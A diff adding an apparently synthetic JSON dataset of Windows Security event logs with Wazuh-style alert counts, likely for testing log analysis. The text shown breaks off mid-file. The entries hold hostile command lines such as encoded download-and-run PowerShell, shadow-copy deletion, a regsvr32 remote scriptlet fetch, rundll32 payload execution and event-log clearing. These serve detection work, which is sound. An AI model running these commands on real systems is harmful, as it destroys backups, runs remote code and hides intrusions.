@@ -1,0 +1,503 @@
+[
+  {
+    "batch_id": 1,
+    "timestamp": "2026-05-27",
+    "start_line": 1,
+    "end_line": 50,
+    "window_group": "windows_preview_1",
+    "input_logs": [
+      "Line=3 Time=\"2026-05-27 01:00:27\" EventID=4625 Host=\"WIN-WS042\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"helpdesk\" SourceIP=\"91.234.99.10\" RelatedSourceIP=\"91.234.99.10\" LogonType=\"3\" Evidence=\"Account=helpdesk; SourceIP=91.234.99.10; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=4 Time=\"2026-05-27 01:00:43\" EventID=4688 Host=\"WIN-SQL01\" Action=\"Suspicious process execution - encoded PowerShell\" Outcome=\"Success\" Account=\"john\" SourceIP=\"N/A\" RelatedSourceIP=\"198.51.100.23\" Process=\"C:\\Windows\\System32\\powershell.exe\" CommandLine=\"powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAG4AZQB3AC0AbwBiAGoAZQBjAHQAIABuAGUAdAAuAHcAZQBiAGMAbABpAGUAbgB0ACkA\" Evidence=\"Process=C:\\Windows\\System32\\powershell.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAG4AZQB3AC0AbwBiAGoAZQBjAHQAIABuAGUAdAAuAHcAZQBiAGMAbABpAGUAbgB0ACkA; Account=john\"",
+      "Line=9 Time=\"2026-05-27 01:01:32\" EventID=4688 Host=\"WIN-SQL01\" Action=\"Shadow copies deleted via vssadmin\" Outcome=\"Success\" Account=\"john\" SourceIP=\"N/A\" RelatedSourceIP=\"198.51.100.23\" Process=\"C:\\Windows\\System32\\vssadmin.exe\" CommandLine=\"vssadmin.exe delete shadows /all /quiet\" Evidence=\"Process=C:\\Windows\\System32\\vssadmin.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=vssadmin.exe delete shadows /all /quiet; Account=john\"",
+      "Line=17 Time=\"2026-05-27 01:03:16\" EventID=4688 Host=\"WIN-WS042\" Action=\"Process created\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"N/A\" RelatedSourceIP=\"45.83.64.12\" Process=\"C:\\Windows\\System32\\cmd.exe\" CommandLine=\"cmd.exe /c whoami && ipconfig /all && net user\" Evidence=\"Process=C:\\Windows\\System32\\cmd.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=cmd.exe /c whoami && ipconfig /all && net user; Account=administrator\"",
+      "Line=25 Time=\"2026-05-27 01:04:48\" EventID=1102 Host=\"WIN-DC01\" Action=\"Audit log cleared\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"N/A\" RelatedSourceIP=\"91.234.99.10\" Evidence=\"SubjectAccount=svc_backup; LogName=Security\"",
+      "Line=28 Time=\"2026-05-27 01:05:07\" EventID=4732 Host=\"WIN-DC01\" Action=\"User added to local group\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"N/A\" RelatedSourceIP=\"45.83.64.12\" Evidence=\"Member=-; Group=-; Account=administrator\"",
+      "Line=29 Time=\"2026-05-27 01:05:13\" EventID=4625 Host=\"WIN-FS01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"helpdesk\" SourceIP=\"91.234.99.10\" RelatedSourceIP=\"91.234.99.10\" LogonType=\"3\" Evidence=\"Account=helpdesk; SourceIP=91.234.99.10; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=39 Time=\"2026-05-27 01:06:53\" EventID=4625 Host=\"WIN-WS042\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"guest\" SourceIP=\"198.51.100.23\" RelatedSourceIP=\"198.51.100.23\" LogonType=\"3\" Evidence=\"Account=guest; SourceIP=198.51.100.23; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=45 Time=\"2026-05-27 01:08:04\" EventID=4624 Host=\"WIN-WEB01\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"103.99.0.122\" RelatedSourceIP=\"103.99.0.122\" LogonType=\"10\" Evidence=\"Account=svc_backup; SourceIP=103.99.0.122; LogonType=10; Workstation=-\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 9,
+    "wazuh_analysis": [
+      {
+        "description": "Failed logon: 3 events"
+      },
+      {
+        "description": "Suspicious process execution - encoded PowerShell: 1 events"
+      },
+      {
+        "description": "Shadow copies deleted via vssadmin: 1 events"
+      },
+      {
+        "description": "Process created: 11 events"
+      },
+      {
+        "description": "Special privileges assigned to new logon: 5 events"
+      },
+      {
+        "description": "Audit log cleared: 1 events"
+      },
+      {
+        "description": "User added to local group: 1 events"
+      },
+      {
+        "description": "Successful logon: 3 events"
+      }
+    ]
+  },
+  {
+    "batch_id": 2,
+    "timestamp": "2026-05-27",
+    "start_line": 51,
+    "end_line": 100,
+    "window_group": "windows_preview_2",
+    "input_logs": [
+      "Line=69 Time=\"2026-05-27 01:11:53\" EventID=4625 Host=\"WIN-WEB01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"sqlsvc\" SourceIP=\"185.220.101.44\" RelatedSourceIP=\"185.220.101.44\" LogonType=\"3\" Evidence=\"Account=sqlsvc; SourceIP=185.220.101.44; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=70 Time=\"2026-05-27 01:11:58\" EventID=4720 Host=\"WIN-WS042\" Action=\"User account created\" Outcome=\"Success\" Account=\"adm_temp\" SourceIP=\"N/A\" RelatedSourceIP=\"103.99.0.122\" Evidence=\"Account=adm_temp\"",
+      "Line=72 Time=\"2026-05-27 01:12:11\" EventID=4624 Host=\"WIN-WEB01\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"admin\" SourceIP=\"198.51.100.23\" RelatedSourceIP=\"198.51.100.23\" LogonType=\"10\" Evidence=\"Account=admin; SourceIP=198.51.100.23; LogonType=10; Workstation=-\"",
+      "Line=81 Time=\"2026-05-27 01:13:52\" EventID=4688 Host=\"WIN-DC01\" Action=\"Proxy execution via regsvr32\" Outcome=\"Success\" Account=\"john\" SourceIP=\"N/A\" RelatedSourceIP=\"198.51.100.23\" Process=\"C:\\Windows\\System32\\regsvr32.exe\" CommandLine=\"regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll\" Evidence=\"Process=C:\\Windows\\System32\\regsvr32.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll; Account=john\"",
+      "Line=85 Time=\"2026-05-27 01:14:38\" EventID=7045 Host=\"WIN-DC01\" Action=\"Windows service installed\" Outcome=\"Success\" Account=\"-\" SourceIP=\"N/A\" RelatedSourceIP=\"N/A\" ServiceName=\"WinUpdateSvc\" ServiceFile=\"C:\\ProgramData\\a.exe\" Evidence=\"ServiceName=WinUpdateSvc; ServiceFile=C:\\ProgramData\\a.exe\"",
+      "Line=89 Time=\"2026-05-27 01:15:13\" EventID=4624 Host=\"WIN-WEB01\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"198.51.100.23\" RelatedSourceIP=\"198.51.100.23\" LogonType=\"10\" Evidence=\"Account=svc_backup; SourceIP=198.51.100.23; LogonType=10; Workstation=-\"",
+      "Line=91 Time=\"2026-05-27 01:15:30\" EventID=4625 Host=\"WIN-WS042\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"backup\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=backup; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=93 Time=\"2026-05-27 01:15:41\" EventID=4720 Host=\"WIN-WEB01\" Action=\"User account created\" Outcome=\"Success\" Account=\"support1\" SourceIP=\"N/A\" RelatedSourceIP=\"N/A\" Evidence=\"Account=support1\"",
+      "Line=94 Time=\"2026-05-27 01:15:53\" EventID=7045 Host=\"WIN-WS042\" Action=\"Windows service installed\" Outcome=\"Success\" Account=\"-\" SourceIP=\"N/A\" RelatedSourceIP=\"N/A\" ServiceName=\"WinUpdateSvc\" ServiceFile=\"C:\\ProgramData\\a.exe\" Evidence=\"ServiceName=WinUpdateSvc; ServiceFile=C:\\ProgramData\\a.exe\"",
+      "Line=99 Time=\"2026-05-27 01:16:41\" EventID=4732 Host=\"WIN-FS01\" Action=\"User added to local group\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"N/A\" RelatedSourceIP=\"45.83.64.12\" Evidence=\"Member=-; Group=-; Account=administrator\"",
+      "Line=100 Time=\"2026-05-27 01:16:50\" EventID=4624 Host=\"WIN-DC01\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"103.99.0.122\" RelatedSourceIP=\"103.99.0.122\" LogonType=\"10\" Evidence=\"Account=administrator; SourceIP=103.99.0.122; LogonType=10; Workstation=-\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 11,
+    "wazuh_analysis": [
+      {
+        "description": "Process created: 8 events"
+      },
+      {
+        "description": "Special privileges assigned to new logon: 6 events"
+      },
+      {
+        "description": "Failed logon: 2 events"
+      },
+      {
+        "description": "User account created: 2 events"
+      },
+      {
+        "description": "Successful logon: 4 events"
+      },
+      {
+        "description": "Proxy execution via regsvr32: 1 events"
+      },
+      {
+        "description": "Windows service installed: 2 events"
+      },
+      {
+        "description": "User added to local group: 1 events"
+      }
+    ]
+  },
+  {
+    "batch_id": 3,
+    "timestamp": "2026-05-27",
+    "start_line": 101,
+    "end_line": 150,
+    "window_group": "windows_preview_3",
+    "input_logs": [
+      "Line=105 Time=\"2026-05-27 01:17:46\" EventID=4625 Host=\"WIN-DC01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"mary\" SourceIP=\"103.99.0.122\" RelatedSourceIP=\"103.99.0.122\" LogonType=\"3\" Evidence=\"Account=mary; SourceIP=103.99.0.122; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=113 Time=\"2026-05-27 01:19:01\" EventID=4625 Host=\"WIN-WS042\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"sqlsvc\" SourceIP=\"91.234.99.10\" RelatedSourceIP=\"91.234.99.10\" LogonType=\"3\" Evidence=\"Account=sqlsvc; SourceIP=91.234.99.10; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=118 Time=\"2026-05-27 01:19:46\" EventID=1102 Host=\"WIN-WEB01\" Action=\"Audit log cleared\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"N/A\" RelatedSourceIP=\"198.51.100.23\" Evidence=\"SubjectAccount=svc_backup; LogName=Security\"",
+      "Line=121 Time=\"2026-05-27 01:20:16\" EventID=4688 Host=\"WIN-WS042\" Action=\"Scheduled task created via schtasks\" Outcome=\"Success\" Account=\"john\" SourceIP=\"N/A\" RelatedSourceIP=\"198.51.100.23\" Process=\"C:\\Windows\\System32\\schtasks.exe\" CommandLine=\"schtasks.exe /Create /SC MINUTE /MO 5 /TN WindowsUpdateCheck /TR C:\\ProgramData\\a.exe\" Evidence=\"Process=C:\\Windows\\System32\\schtasks.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=schtasks.exe /Create /SC MINUTE /MO 5 /TN WindowsUpdateCheck /TR C:\\ProgramData\\a.exe; Account=john\"",
+      "Line=123 Time=\"2026-05-27 01:20:34\" EventID=4625 Host=\"WIN-SQL01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"mary\" SourceIP=\"103.99.0.122\" RelatedSourceIP=\"103.99.0.122\" LogonType=\"3\" Evidence=\"Account=mary; SourceIP=103.99.0.122; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=127 Time=\"2026-05-27 01:21:11\" EventID=7045 Host=\"WIN-FS01\" Action=\"Windows service installed\" Outcome=\"Success\" Account=\"-\" SourceIP=\"N/A\" RelatedSourceIP=\"N/A\" ServiceName=\"RemoteHelper\" ServiceFile=\"C:\\ProgramData\\svhost.exe\" Evidence=\"ServiceName=RemoteHelper; ServiceFile=C:\\ProgramData\\svhost.exe\"",
+      "Line=130 Time=\"2026-05-27 01:21:48\" EventID=4720 Host=\"WIN-WEB01\" Action=\"User account created\" Outcome=\"Success\" Account=\"backup_svc\" SourceIP=\"N/A\" RelatedSourceIP=\"91.234.99.10\" Evidence=\"Account=backup_svc\"",
+      "Line=138 Time=\"2026-05-27 01:23:04\" EventID=4688 Host=\"WIN-SQL01\" Action=\"Proxy execution via regsvr32\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"N/A\" RelatedSourceIP=\"198.51.100.23\" Process=\"C:\\Windows\\System32\\regsvr32.exe\" CommandLine=\"regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll\" Evidence=\"Process=C:\\Windows\\System32\\regsvr32.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll; Account=svc_backup\"",
+      "Line=141 Time=\"2026-05-27 01:23:38\" EventID=4624 Host=\"WIN-WEB01\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"103.99.0.122\" RelatedSourceIP=\"103.99.0.122\" LogonType=\"10\" Evidence=\"Account=administrator; SourceIP=103.99.0.122; LogonType=10; Workstation=-\"",
+      "Line=145 Time=\"2026-05-27 01:24:07\" EventID=4624 Host=\"WIN-WS042\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"10\" Evidence=\"Account=svc_backup; SourceIP=45.83.64.12; LogonType=10; Workstation=-\"",
+      "Line=150 Time=\"2026-05-27 01:24:43\" EventID=4625 Host=\"WIN-FS01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"helpdesk\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=helpdesk; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 11,
+    "wazuh_analysis": [
+      {
+        "description": "Special privileges assigned to new logon: 3 events"
+      },
+      {
+        "description": "Process created: 7 events"
+      },
+      {
+        "description": "Failed logon: 4 events"
+      },
+      {
+        "description": "Successful logon: 6 events"
+      },
+      {
+        "description": "Audit log cleared: 1 events"
+      },
+      {
+        "description": "Scheduled task created via schtasks: 1 events"
+      },
+      {
+        "description": "Windows service installed: 1 events"
+      },
+      {
+        "description": "User account created: 1 events"
+      },
+      {
+        "description": "Proxy execution via regsvr32: 1 events"
+      }
+    ]
+  },
+  {
+    "batch_id": 4,
+    "timestamp": "2026-05-27",
+    "start_line": 151,
+    "end_line": 200,
+    "window_group": "windows_preview_4",
+    "input_logs": [
+      "Line=155 Time=\"2026-05-27 01:25:52\" EventID=4624 Host=\"WIN-SQL01\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"admin\" SourceIP=\"185.220.101.44\" RelatedSourceIP=\"185.220.101.44\" LogonType=\"10\" Evidence=\"Account=admin; SourceIP=185.220.101.44; LogonType=10; Workstation=-\"",
+      "Line=159 Time=\"2026-05-27 01:26:37\" EventID=7045 Host=\"WIN-DC01\" Action=\"Windows service installed\" Outcome=\"Success\" Account=\"-\" SourceIP=\"N/A\" RelatedSourceIP=\"N/A\" ServiceName=\"RemoteHelper\" ServiceFile=\"C:\\ProgramData\\svhost.exe\" Evidence=\"ServiceName=RemoteHelper; ServiceFile=C:\\ProgramData\\svhost.exe\"",
+      "Line=164 Time=\"2026-05-27 01:27:37\" EventID=4732 Host=\"WIN-WEB01\" Action=\"User added to local group\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"N/A\" RelatedSourceIP=\"45.83.64.12\" Evidence=\"Member=-; Group=-; Account=svc_backup\"",
+      "Line=165 Time=\"2026-05-27 01:27:47\" EventID=4625 Host=\"WIN-WS042\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"sqlsvc\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=sqlsvc; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=170 Time=\"2026-05-27 01:28:40\" EventID=4625 Host=\"WIN-DC01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"helpdesk\" SourceIP=\"103.99.0.122\" RelatedSourceIP=\"103.99.0.122\" LogonType=\"3\" Evidence=\"Account=helpdesk; SourceIP=103.99.0.122; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=175 Time=\"2026-05-27 01:29:29\" EventID=4688 Host=\"WIN-DC01\" Action=\"Scheduled task created via schtasks\" Outcome=\"Success\" Account=\"john\" SourceIP=\"N/A\" RelatedSourceIP=\"198.51.100.23\" Process=\"C:\\Windows\\System32\\schtasks.exe\" CommandLine=\"schtasks.exe /Create /SC MINUTE /MO 5 /TN WindowsUpdateCheck /TR C:\\ProgramData\\a.exe\" Evidence=\"Process=C:\\Windows\\System32\\schtasks.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=schtasks.exe /Create /SC MINUTE /MO 5 /TN WindowsUpdateCheck /TR C:\\ProgramData\\a.exe; Account=john\"",
+      "Line=180 Time=\"2026-05-27 01:30:12\" EventID=4625 Host=\"WIN-SQL01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"mary\" SourceIP=\"103.99.0.122\" RelatedSourceIP=\"103.99.0.122\" LogonType=\"3\" Evidence=\"Account=mary; SourceIP=103.99.0.122; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=181 Time=\"2026-05-27 01:30:28\" EventID=4625 Host=\"WIN-SQL01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"john\" SourceIP=\"198.51.100.23\" RelatedSourceIP=\"198.51.100.23\" LogonType=\"3\" Evidence=\"Account=john; SourceIP=198.51.100.23; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=182 Time=\"2026-05-27 01:30:42\" EventID=4688 Host=\"WIN-SQL01\" Action=\"Proxy execution via regsvr32\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"N/A\" RelatedSourceIP=\"103.99.0.122\" Process=\"C:\\Windows\\System32\\regsvr32.exe\" CommandLine=\"regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll\" Evidence=\"Process=C:\\Windows\\System32\\regsvr32.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll; Account=administrator\"",
+      "Line=183 Time=\"2026-05-27 01:30:53\" EventID=4625 Host=\"WIN-WEB01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"svc_backup\" SourceIP=\"203.0.113.77\" RelatedSourceIP=\"203.0.113.77\" LogonType=\"3\" Evidence=\"Account=svc_backup; SourceIP=203.0.113.77; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=189 Time=\"2026-05-27 01:32:08\" EventID=4624 Host=\"WIN-WEB01\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"198.51.100.23\" RelatedSourceIP=\"198.51.100.23\" LogonType=\"10\" Evidence=\"Account=svc_backup; SourceIP=198.51.100.23; LogonType=10; Workstation=-\"",
+      "Line=195 Time=\"2026-05-27 01:33:14\" EventID=4720 Host=\"WIN-DC01\" Action=\"User account created\" Outcome=\"Success\" Account=\"adm_temp\" SourceIP=\"N/A\" RelatedSourceIP=\"103.99.0.122\" Evidence=\"Account=adm_temp\"",
+      "Line=196 Time=\"2026-05-27 01:33:27\" EventID=4688 Host=\"WIN-WEB01\" Action=\"Proxy execution via regsvr32\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"N/A\" RelatedSourceIP=\"103.99.0.122\" Process=\"C:\\Windows\\System32\\regsvr32.exe\" CommandLine=\"regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll\" Evidence=\"Process=C:\\Windows\\System32\\regsvr32.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll; Account=administrator\"",
+      "Line=198 Time=\"2026-05-27 01:33:49\" EventID=4688 Host=\"WIN-WS042\" Action=\"Proxy execution via rundll32\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"N/A\" RelatedSourceIP=\"103.99.0.122\" Process=\"C:\\Windows\\System32\\rundll32.exe\" CommandLine=\"rundll32.exe C:\\Windows\\Temp\\payload.dll,Start\" Evidence=\"Process=C:\\Windows\\System32\\rundll32.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=rundll32.exe C:\\Windows\\Temp\\payload.dll,Start; Account=administrator\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 14,
+    "wazuh_analysis": [
+      {
+        "description": "Process created: 4 events"
+      },
+      {
+        "description": "Successful logon: 7 events"
+      },
+      {
+        "description": "Windows service installed: 1 events"
+      },
+      {
+        "description": "Special privileges assigned to new logon: 7 events"
+      },
+      {
+        "description": "User added to local group: 1 events"
+      },
+      {
+        "description": "Failed logon: 5 events"
+      },
+      {
+        "description": "Scheduled task created via schtasks: 1 events"
+      },
+      {
+        "description": "Proxy execution via regsvr32: 2 events"
+      },
+      {
+        "description": "User account created: 1 events"
+      },
+      {
+        "description": "Proxy execution via rundll32: 1 events"
+      }
+    ]
+  },
+  {
+    "batch_id": 5,
+    "timestamp": "2026-05-27",
+    "start_line": 201,
+    "end_line": 250,
+    "window_group": "windows_preview_5",
+    "input_logs": [
+      "Line=202 Time=\"2026-05-27 01:34:27\" EventID=4625 Host=\"WIN-WS042\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"admin\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=admin; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=206 Time=\"2026-05-27 01:35:05\" EventID=4625 Host=\"WIN-SQL01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"administrator\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=administrator; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=207 Time=\"2026-05-27 01:35:15\" EventID=4625 Host=\"WIN-SQL01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"svc_backup\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=svc_backup; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=208 Time=\"2026-05-27 01:35:21\" EventID=4688 Host=\"WIN-SQL01\" Action=\"Proxy execution via regsvr32\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"N/A\" RelatedSourceIP=\"45.83.64.12\" Process=\"C:\\Windows\\System32\\regsvr32.exe\" CommandLine=\"regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll\" Evidence=\"Process=C:\\Windows\\System32\\regsvr32.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=regsvr32.exe /s /n /u /i:http://103.99.0.122/sct scrobj.dll; Account=administrator\"",
+      "Line=211 Time=\"2026-05-27 01:35:53\" EventID=7045 Host=\"WIN-SQL01\" Action=\"Windows service installed\" Outcome=\"Success\" Account=\"-\" SourceIP=\"N/A\" RelatedSourceIP=\"N/A\" ServiceName=\"RemoteHelper\" ServiceFile=\"C:\\ProgramData\\a.exe\" Evidence=\"ServiceName=RemoteHelper; ServiceFile=C:\\ProgramData\\a.exe\"",
+      "Line=213 Time=\"2026-05-27 01:36:22\" EventID=1102 Host=\"WIN-FS01\" Action=\"Audit log cleared\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"N/A\" RelatedSourceIP=\"45.83.64.12\" Evidence=\"SubjectAccount=administrator; LogName=Security\"",
+      "Line=215 Time=\"2026-05-27 01:36:32\" EventID=4624 Host=\"WIN-SQL01\" Action=\"Successful logon\" Outcome=\"Success\" Account=\"administrator\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"10\" Evidence=\"Account=administrator; SourceIP=45.83.64.12; LogonType=10; Workstation=-\"",
+      "Line=221 Time=\"2026-05-27 01:37:23\" EventID=4625 Host=\"WIN-DC01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"admin\" SourceIP=\"91.234.99.10\" RelatedSourceIP=\"91.234.99.10\" LogonType=\"3\" Evidence=\"Account=admin; SourceIP=91.234.99.10; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=223 Time=\"2026-05-27 01:37:40\" EventID=4625 Host=\"WIN-WS042\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"administrator\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=administrator; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=227 Time=\"2026-05-27 01:38:30\" EventID=4625 Host=\"WIN-WEB01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"john\" SourceIP=\"103.99.0.122\" RelatedSourceIP=\"103.99.0.122\" LogonType=\"3\" Evidence=\"Account=john; SourceIP=103.99.0.122; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=232 Time=\"2026-05-27 01:39:19\" EventID=4625 Host=\"WIN-WEB01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"admin\" SourceIP=\"185.220.101.44\" RelatedSourceIP=\"185.220.101.44\" LogonType=\"3\" Evidence=\"Account=admin; SourceIP=185.220.101.44; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=234 Time=\"2026-05-27 01:39:39\" EventID=4720 Host=\"WIN-WS042\" Action=\"User account created\" Outcome=\"Success\" Account=\"backup_svc\" SourceIP=\"N/A\" RelatedSourceIP=\"91.234.99.10\" Evidence=\"Account=backup_svc\"",
+      "Line=239 Time=\"2026-05-27 01:40:19\" EventID=4688 Host=\"WIN-WEB01\" Action=\"Security event log cleared via wevtutil\" Outcome=\"Success\" Account=\"svc_backup\" SourceIP=\"N/A\" RelatedSourceIP=\"45.83.64.12\" Process=\"C:\\Windows\\System32\\wevtutil.exe\" CommandLine=\"wevtutil.exe cl Security\" Evidence=\"Process=C:\\Windows\\System32\\wevtutil.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=wevtutil.exe cl Security; Account=svc_backup\"",
+      "Line=248 Time=\"2026-05-27 01:41:47\" EventID=4688 Host=\"WIN-WS042\" Action=\"Process created\" Outcome=\"Success\" Account=\"john\" SourceIP=\"N/A\" RelatedSourceIP=\"103.99.0.122\" Process=\"C:\\Windows\\System32\\cmd.exe\" CommandLine=\"cmd.exe /c whoami && ipconfig /all && net user\" Evidence=\"Process=C:\\Windows\\System32\\cmd.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=cmd.exe /c whoami && ipconfig /all && net user; Account=john\"",
+      "Line=249 Time=\"2026-05-27 01:41:51\" EventID=4625 Host=\"WIN-WEB01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"svc_backup\" SourceIP=\"185.220.101.44\" RelatedSourceIP=\"185.220.101.44\" LogonType=\"3\" Evidence=\"Account=svc_backup; SourceIP=185.220.101.44; LogonType=3; Reason=Unknown user name or bad password\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 15,
+    "wazuh_analysis": [
+      {
+        "description": "Special privileges assigned to new logon: 6 events"
+      },
+      {
+        "description": "Failed logon: 8 events"
+      },
+      {
+        "description": "Process created: 4 events"
+      },
+      {
+        "description": "Proxy execution via regsvr32: 1 events"
+      },
+      {
+        "description": "Windows service installed: 1 events"
+      },
+      {
+        "description": "Audit log cleared: 1 events"
+      },
+      {
+        "description": "Successful logon: 7 events"
+      },
+      {
+        "description": "User account created: 1 events"
+      },
+      {
+        "description": "Security event log cleared via wevtutil: 1 events"
+      }
+    ]
+  },
+  {
+    "batch_id": 6,
+    "timestamp": "2026-05-27",
+    "start_line": 251,
+    "end_line": 300,
+    "window_group": "windows_preview_6",
+    "input_logs": [
+      "Line=253 Time=\"2026-05-27 01:42:34\" EventID=4688 Host=\"WIN-WEB01\" Action=\"Scheduled task created via schtasks\" Outcome=\"Success\" Account=\"john\" SourceIP=\"N/A\" RelatedSourceIP=\"103.99.0.122\" Process=\"C:\\Windows\\System32\\schtasks.exe\" CommandLine=\"schtasks.exe /Create /SC MINUTE /MO 5 /TN WindowsUpdateCheck /TR C:\\ProgramData\\a.exe\" Evidence=\"Process=C:\\Windows\\System32\\schtasks.exe; Parent=C:\\Windows\\System32\\cmd.exe; CommandLine=schtasks.exe /Create /SC MINUTE /MO 5 /TN WindowsUpdateCheck /TR C:\\ProgramData\\a.exe; Account=john\"",
+      "Line=254 Time=\"2026-05-27 01:42:40\" EventID=4625 Host=\"WIN-WEB01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"mary\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=mary; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\"",
+      "Line=264 Time=\"2026-05-27 01:44:15\" EventID=4625 Host=\"WIN-SQL01\" Action=\"Failed logon\" Outcome=\"Failure\" Account=\"administrator\" SourceIP=\"45.83.64.12\" RelatedSourceIP=\"45.83.64.12\" LogonType=\"3\" Evidence=\"Account=administrator; SourceIP=45.83.64.12; LogonType=3; Reason=Unknown user name or bad password\"",
